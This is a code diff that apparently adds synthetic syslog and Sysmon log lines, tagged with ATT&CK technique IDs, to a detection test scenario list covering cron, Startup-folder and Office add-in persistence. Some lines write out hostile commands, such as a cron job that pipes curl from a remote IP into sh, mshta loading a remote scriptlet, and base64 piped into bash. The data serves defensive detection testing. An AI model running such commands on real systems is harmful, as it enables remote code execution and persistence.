@@ -1488,4 +1488,17 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1218.005", desc: "mshta driving a javascript: URI into a remote scriptlet", line: "<134>Aug 31 05:40:05 win11 sysmon: Process Create CommandLine: mshta.exe javascript:a=GetObject('script:http://45.9.148.99/x.sct')" },
   { technique: "T1027", desc: "base64 -d piped straight into bash", line: "<134>Aug 31 05:40:06 lin04 shell: echo ZWNobyBoaSB0aGVyZSBmcm9tIGJhc2U2NA== | base64 -d | bash" },
   { technique: "T1027", desc: "Assembly.Load fed by FromBase64String, sink written first", line: "<134>Aug 31 05:40:07 win11 powershell: [Reflection.Assembly]::Load([Convert]::FromBase64String($b)) ; [x]::Run()" },
+
+  // ── 2.1198.0 — cron and the Startup folder ────────────────────────────
+  // Five cron rules and three Startup-folder rules, one technique each. The
+  // survivors read the artefact; the retired seven read a verdict.
+  { technique: "T1053.003", desc: "auditd records a crontab write under the cron_modify key", line: "<134>Aug 31 06:10:01 lin04 auditd: type=SYSCALL syscall=257 comm=\"crontab\" exe=\"/usr/bin/crontab\" key=\"cron_modify\" name=\"/var/spool/cron/crontabs/deploy\"" },
+  { technique: "T1053.003", desc: "crontab logs the start of an interactive edit", line: "<134>Aug 31 06:10:02 lin04 crontab: (bob) BEGIN EDIT (bob)" },
+  { technique: "T1053.003", desc: "crontab logs the replacement it wrote", line: "<134>Aug 31 06:10:03 lin04 crontab: (bob) REPLACE (bob)" },
+  { technique: "T1053.003", desc: "Downloader appended into /etc/cron.d", line: "<134>Aug 31 06:10:04 lin04 shell: echo '*/5 * * * * curl http://45.9.148.99/p.sh | /bin/sh' >> /etc/cron.d/update" },
+  { technique: "T1053.003", desc: "auditd PATH record naming /etc/crontab", line: "<134>Aug 31 06:10:05 lin04 auditd: type=PATH name=\"/etc/crontab\" nametype=NORMAL syscall=257 comm=\"bash\"" },
+  { technique: "T1547.001", desc: "Executable dropped into a user's Startup folder", line: "<134>Aug 31 06:10:06 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\cmd.exe TargetFilename: C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\updater.exe" },
+  { technique: "T1547.001", desc: "Script dropped into the all-users Startup folder", line: "<134>Aug 31 06:10:07 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\wscript.exe TargetFilename: C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\run.vbs" },
+  { technique: "T1137.006", desc: "XLL add-in dropped into Excel's XLSTART directory", line: "<134>Aug 31 06:10:08 win11 sysmon: FileCreate Image: C:\\Windows\\System32\\cmd.exe TargetFilename: C:\\Users\\bob\\AppData\\Roaming\\Microsoft\\Excel\\XLSTART\\evil.xll" },
+  { technique: "T1137.006", desc: "Office add-in registered against a manifest in a user profile", line: "<134>Aug 31 06:10:09 win11 sysmon: RegistryEvent (Value Set) TargetObject: HKCU\\Software\\Microsoft\\Office\\16.0\\Excel\\Addins\\Updater\\Manifest Details: C:\\Users\\bob\\AppData\\Roaming\\a.vsto" },
 ];
